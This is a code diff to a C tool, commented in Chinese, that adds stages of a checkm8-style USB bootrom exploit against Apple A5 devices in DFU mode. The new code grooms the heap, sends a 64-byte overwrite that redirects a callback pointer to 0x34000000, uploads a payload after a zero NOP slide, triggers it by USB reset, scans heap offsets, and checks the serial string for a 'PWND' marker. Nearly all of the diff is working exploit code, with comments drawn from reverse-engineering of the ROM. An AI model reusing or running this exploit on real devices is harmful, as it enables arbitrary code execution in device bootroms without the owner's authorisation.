@@ -2521,6 +2521,22 @@ static void run_s3_script(const char *steps)
             g_asyncNoStatus = 0;
             printf("      [ovr] overwrite 128/64 no-status stop=%luus setup=%luus sent=%lu cc=%lu resid=0x%lX\n",
                    stopUs, setupUs, sent, cc, g_lastResid);
+        } else if (strcmp(tok, "ovrp") == 0) {
+            /* 不带 0xCC 垫包的 overwrite：SETUP 00/00 w=0x40 + 64B overwrite 单包（DATA1）。
+               参考实现的 MAX3421E 首包 toggle 不匹配被设备丢弃，设备真正收到的就是
+               第二包 overwrite（落在 64B 缓冲 offset 0，回调指针 +0x34 写 0x34000000）；
+               xHC 首包 DATA1 会被设备收下，再垫 0xCC 会把 overwrite 挤到 +0x40，
+               +0x34 的回调指针变成 0xCCCCCCCC → 一命中就跳飞/看门狗重启。 */
+            unsigned long stopUs = getenv("A5X_OV_STOP_US") ? strtoul(getenv("A5X_OV_STOP_US"), NULL, 10) : 1500;
+            unsigned long setupUs = getenv("A5X_OVR_SETUP_US") ? strtoul(getenv("A5X_OVR_SETUP_US"), NULL, 10) : 0;
+            memcpy(data, g_a5_overwrite, 0x40);
+            g_asyncDataLen = 0x40; g_asyncSetupDelay = setupUs;
+            g_asyncNoStatus = 1;
+            sent = 0; cc = 0;
+            cc = async_ctrl(0x00, 0x00, 0, 0, 0x40, data, stopUs, &sent);
+            g_asyncDataLen = 0; g_asyncSetupDelay = 0; g_asyncNoStatus = 0;
+            printf("      [ovrp] overwrite 64/64 no-prefix no-status stop=%luus setup=%luus sent=%lu cc=%lu resid=0x%lX\n",
+                   stopUs, setupUs, sent, cc, g_lastResid);
         } else if (strcmp(tok, "payr") == 0) {
             /* a5mate 风格 raw payload：SETUP 21/01 w=0x280 + 11 包（0xCC + 10×payload），
                不写 Status TRB；发完短停（默认 1.5ms）Stop，调用方随即做 USB reset。 */
@@ -2538,6 +2554,20 @@ static void run_s3_script(const char *steps)
             g_asyncNoStatus = 0;
             printf("      [payr] payload 704/640 no-status stop=%luus setup=%luus sent=%lu cc=%lu resid=0x%lX\n",
                    stopUs, setupUs, sent, cc, g_lastResid);
+        } else if (strcmp(tok, "payp") == 0) {
+            /* 不带 0xCC 垫包的 payload：SETUP 21/01 w=0x280 + 640B（10 包）全是 payload[0..640]。
+               参考实现前面垫一个 0xCC 包（MAX3421E 的 toggle 会把首包 ACK 丢弃），
+               xHC 按规范用 DATA1 发首包、设备会真的收下 → 等价于 payload 整体后移 0x40、
+               尾部少 64B。这里直接把纯 payload 当第一包数据发，让设备收到的 640B 恰好是 payload。 */
+            unsigned long stopUs = getenv("A5X_PAY_STOP_US") ? strtoul(getenv("A5X_PAY_STOP_US"), NULL, 10) : 6000;
+            memcpy(data, g_a5_payload_8942, 640);
+            g_asyncDataLen = 640; g_asyncSetupDelay = 0;
+            g_asyncNoStatus = 1;
+            sent = 0; cc = 0;
+            cc = async_ctrl(0x21, 1, 0, 0, 640, data, stopUs, &sent);
+            g_asyncDataLen = 0; g_asyncNoStatus = 0;
+            printf("      [payp] payload 640/640 no-prefix no-status stop=%luus sent=%lu cc=%lu resid=0x%lX\n",
+                   stopUs, sent, cc, g_lastResid);
         } else if (strcmp(tok, "sub") == 0) {
             cc = submit_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, NULL, 64);
             printf("      [sub] submit Setup+Data64 cc=%lu\n", cc);
@@ -2561,6 +2591,183 @@ static void a5x_reset_wait_ms(void)
     if (ms) Sleep((DWORD)ms);
 }
 
+/* ============ A5 堆落点扫描（A5X_SCAN_LIST） ============
+   ROM 侧的机制（已用 8942 ROM 反编译核对）：
+     大包 SETUP 21/01 w=W 发出后被复位打断且设备侧只收下 K 包（W=(K+1)*0x40），
+     退出重入 DFU 后：G_RCVD=K*0x40、G_LEN=W、G_BUF=旧 io_buffer+K*0x40、
+     expected=W、offset=0。
+     此时把 64 字节 overwrite（[0]=8 [4]=2 是 0x40 块头，+0x34 回调=0x34000000）
+     作为 00/00 w=0x40 的数据发出去：它被写进 旧io_buffer+K*0x40（也就是块头位置），
+     同时把 G_RCVD 凑满 W → 完成回调 FUN_3f00803c(W)：从当前 io_buffer 拷 W 字节
+     全零到 0x34000000（= ARM NOP 滑梯）、offset=W、state=5。
+     再发 21/01 w=0x280 的 640B payload：完成回调把它拷到 0x34000000+W。
+     最后 USB 复位：FUN_3f0030f4(0x80) 清 EP0 挂起请求队列时调 FUN_3f0074e8：
+     obj+0x14(callback) 被 overwrite 改成 0x34000000 → 滑过 W 字节零 → payload。
+   所以 K 就是"overwrite 在旧 io_buffer 里的落点"的直接旋钮：
+     目标 request 对象块头位于 旧io+0x640 时 K=25（参考实现）。
+   每个 (K,P) 组合跑一遍完整循环；P = overwrite 前先排队的半截 GET_DESCRIPTOR
+   请求个数（每个占一个 0x40 块，把堆里后来的 request 对象向后推）。 */
+static int a5x_try_once(unsigned long K, int pads, int verbose)
+{
+    unsigned long die[2] = { 1, 0x103 };
+    unsigned long cc = 0;
+    unsigned char buf[0x100];
+    static unsigned char data[0x1000];
+    char ser[256];
+    unsigned long W = (K + 1) * 0x40;
+    int i;
+
+    /* 0) 先来一笔合规的 21/01 w=0x40（1 包）：读满后 offset=0x40，
+       GS@7 会把 offset 存进 0x3402d970 —— 这个值就是 DFU 退出后 boot
+       拿来"解析镜像"的长度。若为 0，boot 会误判成合法空镜像而跑飞/重启
+       （2026-12-22 扫描首组实测：漏了这笔，复位后设备直接重启回 iOS）。 */
+    memset(data, 0xCC, 0x80);
+    do_ctrl_out_ex(0x21, 1, 0, 0, 0x40, data, 0x40, 1500, &cc);
+    if (verbose) printf("  [try K=%lu P=%d] 21/01 w=0x40 cc=%lu\n", K, pads, cc);
+
+    /* 1) 推到 state=8（ZLP→6, GS→7, GS→8 且 offset=0） */
+    do_ctrl_out(0x21, 1, 0, 0, 0, NULL, &cc);            /* ZLP → state=6 */
+    ZeroMemory(buf, sizeof(buf));
+    do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);                 /* 6 → 7 */
+    ZeroMemory(buf, sizeof(buf));
+    do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);                 /* 7 → 8, offset=0 */
+    if (verbose) printf("  [try K=%lu P=%d] zlp/gs cc=%lu state=%u\n", K, pads, cc, buf[4]);
+
+    /* 2) 大包：SETUP 21/01 w=W，只发 K 包=K*0x40（<W，未完成），随即端口复位。
+       K=0 特例：wLength=0x40 但一个数据包都不发 → 用 LEAK ioctl 的
+       SubmitInNoStatus（只写 Setup+Data TRB 后立刻 STOP/ResetEP）模拟，
+       让设备只收下 SETUP（pending=0x40、G_BUF=A、G_RCVD=0），随后同样复位。 */
+    memset(data, 0xCC, sizeof(data));
+    if (K == 0) {
+        unsigned char lreq[16], lo[16];
+        DWORD gl = 0;
+        unsigned short v0 = 0, ix0 = 0, ln0 = 0x40;
+        unsigned long dly0 = 1500;
+        ZeroMemory(lreq, sizeof(lreq));
+        ZeroMemory(lo, sizeof(lo));
+        lreq[0] = 0x21; lreq[1] = 1;
+        memcpy(lreq + 2, &v0, 2);
+        memcpy(lreq + 4, &ix0, 2);
+        memcpy(lreq + 6, &ln0, 2);
+        memcpy(lreq + 8, &dly0, 4);
+        cc = ioctl(IMAG_XHCI_LEAK, lreq, sizeof(lreq), lo, sizeof(lo), &gl);
+        if (verbose) printf("  [try] big w=0x%lX K=0 setup-only leak ioctl rc=%lu cc=%lu\n",
+                            W, cc, ((unsigned long *)lo)[3]);
+    } else {
+        cc = submit_ctrl(0x21, 1, 0, 0, (int)W, data, (int)(K * 0x40));
+        if (verbose) printf("  [try] big w=0x%lX K=%lu submit cc=%lu\n", W, K, cc);
+    }
+    memset(data, 0, sizeof(data));
+    Sleep(60);
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(20);
+
+    /* 3) P 个半截 GET_DESCRIPTOR(0x81)：每个在设备堆上排一个挂起的 request 对象 */
+    for (i = 0; i < pads; i++) {
+        unsigned long d6[2] = { 0, 0 };
+        unsigned long dly = getenv("A5X_PAD_WAIT") ? strtoul(getenv("A5X_PAD_WAIT"), NULL, 10) : 400;
+        submit_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, NULL, 64);
+        busy_us(dly);
+        ioctl(IMAG_XHCI_STOP, NULL, 0, d6, sizeof(d6), NULL);
+    }
+
+    /* 4) overwrite 64B：SETUP 00/00 w=0x40 + 纯 64B（无 Status）→ 写到 旧io+K*0x40 */
+    memcpy(data, g_a5_overwrite, 0x40);
+    g_asyncDataLen = 0x40; g_asyncSetupDelay = 0; g_asyncNoStatus = 1;
+    {
+        unsigned long sent = 0;
+        cc = async_ctrl(0x00, 0, 0, 0, 0x40, data, 1500, &sent);
+        if (verbose) printf("  [try] ovr sent=%lu cc=%lu resid=0x%lX\n", sent, cc, g_lastResid);
+    }
+    g_asyncDataLen = 0; g_asyncNoStatus = 0;
+
+    /* 5) payload 640B：21/01 w=0x280（无 Status）→ 落到 0x34000000+W */
+    memcpy(data, g_a5_payload_8942, 640);
+    g_asyncDataLen = 640; g_asyncSetupDelay = 0; g_asyncNoStatus = 1;
+    {
+        unsigned long sent = 0;
+        cc = async_ctrl(0x21, 1, 0, 0, 0x280, data, 6000, &sent);
+        if (verbose) printf("  [try] pay sent=%lu cc=%lu resid=0x%lX\n", sent, cc, g_lastResid);
+    }
+    g_asyncDataLen = 0; g_asyncNoStatus = 0;
+
+    /* 6) 触发：USB 复位 → 取消 EP0 挂起请求 → 被改写的 callback → 0x34000000 */
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(300);
+
+    for (i = 0; i < 3; i++) {
+        ZeroMemory(ser, sizeof(ser));
+        read_serial(ser, sizeof(ser));
+        if (strstr(ser, "PWND")) {
+            printf("  >>> [K=%lu P=%d] PWND OK: %s\n", K, pads, ser);
+            return 1;
+        }
+        if (ser[0]) break;
+        Sleep(150);
+    }
+    if (verbose) printf("  [try] after trigger: %s\n", ser[0] ? ser : "(读不到)");
+    return 0;
+}
+
+/* a5try <port>：单次尝试（独立进程）。K/P 由 A5X_TRY_K / A5X_TRY_P 给。
+   读完串号后直接做一次完整 (K,P) 尝试；是否 PWND 由随后的 pwnchk/a5re 新进程确认。 */
+static int a5x_try_cmd(unsigned long port)
+{
+    unsigned long die[2];
+    unsigned long K = getenv("A5X_TRY_K") ? strtoul(getenv("A5X_TRY_K"), NULL, 10) : 25;
+    int pads = getenv("A5X_TRY_P") ? atoi(getenv("A5X_TRY_P")) : 1;
+    char ser[256];
+
+    if (getenv("A5X_SKIPRESET")) {
+        unsigned long f = 1;
+        ioctl(IMAG_XHCI_SETFLAGS, &f, sizeof(f), NULL, 0, NULL);
+    }
+    if (getenv("A5X_BARE")) {
+        unsigned long v = 1;
+        ioctl(IMAG_XHCI_SETBSR, &v, sizeof(v), NULL, 0, NULL);
+    }
+    die[0] = port; die[1] = 0x103;
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(300);
+    ZeroMemory(ser, sizeof(ser));
+    read_serial(ser, sizeof(ser));
+    printf("[a5try] 尝试前串号: %s\n", ser[0] ? ser : "(读不到)");
+    if (strstr(ser, "PWND")) { printf("[a5try] 已经 PWND\n"); return 0; }
+
+    printf("[a5try] === K=%lu P=%d ===\n", K, pads);
+    return a5x_try_once(K, pads, 1) ? 0 : 7;
+}
+
+static int a5x_scan_list(const char *list)
+{
+    char copy[256];
+    char *tok;
+    int n = 0, hit = 0;
+    strncpy(copy, list, sizeof(copy) - 1);
+    copy[sizeof(copy) - 1] = 0;
+    printf("[SCAN] list=\"%s\"\n", copy);
+    for (tok = strtok(copy, ","); tok && !hit; tok = strtok(NULL, ",")) {
+        unsigned long K;
+        int pads = 1;                 /* 默认 1 个 hs：对应参考的 no_leak 挂起请求 */
+        char *colon;
+        while (*tok == ' ') tok++;
+        colon = strchr(tok, ':');
+        if (colon) {
+            *colon = 0;
+            pads = atoi(colon + 1);
+        }
+        K = strtoul(tok, NULL, 10);
+        if (K > 31) { printf("[SCAN] K=%lu 超范围(<=31)\n", K); continue; }
+        n++;
+        printf("[SCAN] === attempt #%d: K=%lu (overwrite@old_io+0x%lX, W=0x%lX) P=%d ===\n",
+               n, K, K * 0x40, (K + 1) * 0x40, pads);
+        hit = a5x_try_once(K, pads, 1);
+        if (hit) break;
+    }
+    printf("[SCAN] 结束：%s（共 %d 次）\n", hit ? "命中 PWND" : "未命中", n);
+    return hit ? 0 : 7;
+}
+
 static int a5x_pwn(unsigned long port)
 {
     unsigned long die[2], cc = 0;
@@ -2571,7 +2778,9 @@ static int a5x_pwn(unsigned long port)
     const unsigned char *payload = g_a5_payload_8940;
     int padding = g_a5_padding_8940;
     const char *cpuname = "8940";
+    int skipPre = getenv("A5X_SKIP_PRECHECK") != NULL;
 
+    ser[0] = 0;   /* skipPre 时不读串号，避免用未初始化内容参与 strstr */
     die[0] = port; die[1] = 0x103;
     if (getenv("A5X_IPWNDFU")) return a5x_ipwndfu(port);
 
@@ -2584,9 +2793,31 @@ static int a5x_pwn(unsigned long port)
 
     ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(300);
-    read_serial(ser, sizeof(ser));
-    printf("  dev: %s\n", ser[0] ? ser : "(读不到)");
-    if (strstr(ser, "PWND:[")) { printf("  已经 pwned\n"); return 0; }
+    /* A5X_PRE_GETDESC：模拟参考 sketch 在阶段1前做的那一笔
+       GET_DESCRIPTOR(device,18B)（is_apple_dfu 检查）。
+       放在 SETFLAGS/SkipResetEp 之前，保证 EP0 处于可恢复状态。 */
+    if (getenv("A5X_PRE_GETDESC")) {
+        unsigned char db[32];
+        int pk;
+        for (pk = 0; pk < 4; pk++) {
+            ZeroMemory(db, sizeof(db));
+            cc = 0;
+            do_ctrl(0x80, 6, 0x0100, 0, 18, db, &cc);
+            if (cc == 1 || cc == 13) break;
+            Sleep(50);
+        }
+        printf("  [PRE-GETDESC] GET_DESCRIPTOR(device,18) cc=%lu tries=%d\n", cc, pk + 1);
+    }
+    if (!skipPre) {
+        read_serial(ser, sizeof(ser));
+        printf("  dev: %s\n", ser[0] ? ser : "(读不到)");
+        if (strstr(ser, "PWND:[")) { printf("  已经 pwned\n"); return 0; }
+    } else {
+        /* 裸模式（BSR=1）下插槽停在 Default，同步控制传输结束时的 Reset EP /
+           SetTRDeq 有被拒的风险；干净 DFU 由用户保证时可直接跳过预检，
+           芯片型号靠 A5X_FORCE_8942 指定。 */
+        printf("  A5X_SKIP_PRECHECK=1：跳过读串号与起始状态预检（假定设备为干净 DFU）\n");
+    }
 
     tlog_open();
     tlog_mark("start");
@@ -2604,7 +2835,7 @@ static int a5x_pwn(unsigned long port)
        上一轮失败会把它留在 5(dnload-idle) / 7(manifest) / 8(wait-reset)，
        此时直接跑出来的数据全是废的。先试一次自愈（ZLP 收尾 → 端口复位），
        还不回 2 就退出，别浪费一整轮。 */
-    {
+    if (!skipPre) {
         int st0 = a7_dfu_state(), k;
         printf("  起始状态=%d %s\n", st0, st0 == 2 ? "(干净)" : "(需要自愈)");
         if (st0 != 2) {
@@ -2647,7 +2878,7 @@ static int a5x_pwn(unsigned long port)
 
     /* 自愈（端口复位）之前读的串号可能为空 —— 复位后设备才稳定。
        重读一次；这次读到 8942 就不会误用 8940 的 payload/padding。 */
-    if (!ser[0] || !strstr(ser, "CPID:")) {
+    if (!skipPre && (!ser[0] || !strstr(ser, "CPID:"))) {
         read_serial(ser, sizeof(ser));
         printf("  自愈后重读 dev: %s\n", ser[0] ? ser : "(仍读不到)");
     }
@@ -2711,8 +2942,7 @@ static int a5x_pwn(unsigned long port)
             int nstop = 0, nshort = 0, nother = 0;
             for (i = 0; i < 620; i++) {
                 unsigned long sent = 0;
-                cc = 0;
-                async_ctrl(0x80, 6, 0x0304, 0x040A, 0x80, NULL, 1500, &sent);
+                cc = async_ctrl(0x80, 6, 0x0304, 0x040A, 0x80, NULL, 1500, &sent);
                 if (cc == 1) { ok++; n1++; }
                 else if (cc == 26) nstop++;
                 else if (cc == 13) nshort++;
@@ -2769,6 +2999,28 @@ static int a5x_pwn(unsigned long port)
         printf("      USB reset（heap_feng_shui → set_global_state）\n");
         ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
         a5x_reset_wait_ms();
+    }
+
+    /* 只做阶段 1（堆风水），做完退出。后续用独立进程 a5try 逐个 (K,P) 尝试，
+       每次进程都重新 INIT xHC（async 无 Status 传输会把同进程的同步 EP0 搞僵，
+       开新进程最干净），设备侧堆状态一直保留在 SRAM 里。 */
+    if (getenv("A5X_STOP_AFTER_STAGE1")) {
+        printf("[STAGES] 阶段1完成并复位，退出（堆状态留在设备上）\n");
+        return 0;
+    }
+
+    /* 扫描模式：阶段 1 完成后，按 A5X_SCAN_LIST 逐个 (K,P) 跑完整"阶段 2+3+触发"循环 */
+    if (getenv("A5X_SCAN_LIST")) {
+        return a5x_scan_list(getenv("A5X_SCAN_LIST"));
+    }
+
+    /* 整轮参数化尝试：阶段1（刚完成并复位）后直接跑 a5x_try_once(K,P)
+       （含阶段2/3/触发）。每组一次完整流程，保证 heap 状态可复现。 */
+    if (getenv("A5X_TRY_K")) {
+        unsigned long K = strtoul(getenv("A5X_TRY_K"), NULL, 10);
+        int pads = getenv("A5X_TRY_P") ? atoi(getenv("A5X_TRY_P")) : 1;
+        printf("[FULLTRY] 阶段1完成并复位，执行参数化尝试 K=%lu P=%d\n", K, pads);
+        return a5x_try_once(K, pads, 1) ? 0 : 7;
     }
 
     /* ---------------- 阶段 2：set global state ---------------- */
@@ -3112,6 +3364,22 @@ a5x_tail:
     if (!getenv("A5X_TAIL_FAST")) Sleep(200);
     ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(getenv("A5X_TAIL_WAIT") ? strtoul(getenv("A5X_TAIL_WAIT"), NULL, 10) : 500);
+    /* A5X_TAIL_SUSP_MS：清 USBCMD.RS 停掉 SOF，让总线静默 ≥4ms 触发设备 USB suspend
+       （GINTSTS bit 0x800 → FUN_3f007664(1) → iface+0x34 回调，即 overwrite 的目标），
+       再恢复 RS。用于验证 payload 是否真被 +0x34 → 0x34000000 调起来。 */
+    if (getenv("A5X_TAIL_SUSP_MS")) {
+        unsigned long ms = strtoul(getenv("A5X_TAIL_SUSP_MS"), NULL, 10);
+        unsigned long cl = rdreg(0x00) & 0xFF;
+        unsigned long cmd = rdreg(cl);
+        unsigned long args[2];
+        args[0] = cl; args[1] = cmd & ~1UL;
+        ioctl(IMAG_XHCI_WRREG, args, sizeof(args), NULL, 0, NULL);
+        Sleep((DWORD)ms);
+        args[1] = cmd | 1UL;
+        ioctl(IMAG_XHCI_WRREG, args, sizeof(args), NULL, 0, NULL);
+        Sleep(30);
+        printf("  [susp] USBCMD=0x%lX，停 RS %lu ms 后恢复\n", cmd, ms);
+    }
     ZeroMemory(ser, sizeof(ser));
     read_serial(ser, sizeof(ser));
     printf("  之后串号: %s\n", ser[0] ? ser : "(读不到)");
@@ -4184,6 +4452,10 @@ int main(int argc, char **argv)
         return a5x_pwn(strtoul(argv[2], NULL, 0));
     }
 
+    if (argc > 2 && strcmp(argv[1], "a5try") == 0) {
+        return a5x_try_cmd(strtoul(argv[2], NULL, 0));
+    }
+
     /* a7r <port> [次数]：连续撞时序窗口，出 PWND 就停 */
     if (argc > 2 && strcmp(argv[1], "a7r") == 0) {
         unsigned long port = strtoul(argv[2], NULL, 0);
@@ -4546,6 +4818,76 @@ int main(int argc, char **argv)
         if (strstr(serial, "PWND:[")) printf("OK pwned\n");
         else printf("FAIL 未 pwned\n");
         return 0;
+    }
+
+    /* pwnchk <port>：复位后带重试地读设备描述符 → iSerialNumber → 字符串描述符，
+       并扫描 1..10 号字符串描述符找 "PWND" 标记。checkm8 的 payload 成功后会把
+       iSerialNumber 改指向新建的描述符，所以不能像 a5re 那样写死 index 4。 */
+    if (argc > 1 && strcmp(argv[1], "pwnchk") == 0) {
+        int port = (argc > 2) ? atoi(argv[2]) : 1;
+        ULONG die[2];
+        DWORD g = 0;
+        unsigned long cc = 0, bsr = 1;
+        int attempt, k;
+        unsigned char dd[32];
+        static unsigned char sd[512];
+        char txt[300];
+        int found = 0;
+        ioctl(IMAG_XHCI_SETBSR, &bsr, sizeof(bsr), NULL, 0, NULL);
+        die[0] = (ULONG)port; die[1] = 0x103;
+        dd[0] = 0;
+        for (attempt = 0; attempt < 8; attempt++) {
+            ZeroMemory(dd, sizeof(dd));
+            ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, &g);
+            Sleep(80);
+            cc = 0;
+            do_ctrl(0x80, 6, 0x0100, 0, 18, dd, &cc);
+            if (dd[0] == 0x12 && dd[1] == 0x01) break;
+            printf("  pwnchk: 设备描述符第 %d 次读失败 cc=%lu b0=%02X\n", attempt + 1, cc, dd[0]);
+            Sleep(150);
+        }
+        if (!(dd[0] == 0x12 && dd[1] == 0x01)) {
+            printf("pwnchk: 设备无响应（读不到设备描述符）\n");
+            return 1;
+        }
+        printf("pwnchk: VID=%02X%02X PID=%02X%02X iSerialNumber=%u\n",
+               dd[9], dd[8], dd[11], dd[10], dd[16]);
+        /* 只读设备描述符的 iSerialNumber 指向的那个字符串描述符：
+           payload 成功后会把 iSerialNumber 改成新建描述符的索引（通常是 5），
+           而扫描不存在的 idx 会让本已脆弱的 USB 栈超时/挂死（watchdog 重启）。 */
+        for (k = 0; k < 1 && !found; k++) {
+            int idx = (int)dd[16];
+            unsigned long c2 = 0;
+            unsigned short wv = (unsigned short)((0x03 << 8) | idx);
+            if (idx <= 0 || (k > 0 && idx == (int)dd[16])) continue;
+            ZeroMemory(sd, sizeof(sd));
+            /* A5 串号描述符 166B：wLength=255 的多包读会空手而归，64B 单包才稳（同 a5re）。 */
+            do_ctrl(0x80, 6, wv, 0x040A, 0x40, sd, &c2);
+            if (!(sd[0] > 2 && sd[1] == 0x03)) {
+                unsigned long c3 = 0;
+                ZeroMemory(sd, sizeof(sd));
+                do_ctrl(0x80, 6, wv, 0x0409, 0x40, sd, &c3);
+                if (sd[0] > 2 && sd[1] == 0x03) c2 = c3;
+            }
+            if (!(sd[0] > 2 && sd[1] == 0x03)) {
+                printf("pwnchk: idx=%d 读失败 cc=%lu b0=%02X\n", idx, c2, sd[0]);
+                Sleep(20);
+                continue;
+            }
+            {
+                int n = sd[0], o = 0, q;
+                /* 只收到前 64B：描述符自身长度 n 可能更大（如 0xA6），别越过实收数据。 */
+                for (q = 2; q < n && q < 0x40 && o < 290; q += 2) {
+                    unsigned short ch = (unsigned short)(sd[q] | (sd[q + 1] << 8));
+                    txt[o++] = (ch < 128) ? (char)ch : '?';
+                }
+                txt[o] = 0;
+            }
+            printf("pwnchk: idx=%d len=%u txt=[%s]\n", idx, (unsigned)sd[0], txt);
+            if (strstr(txt, "PWND")) found = 1;
+        }
+        printf("pwnchk: %s\n", found ? "==> FOUND PWND" : "==> no PWND marker");
+        return found ? 0 : 2;
     }
 
     if (argc > 1 && (strcmp(argv[1], "a5re") == 0 || strcmp(argv[1], "a5pwn") == 0)) {
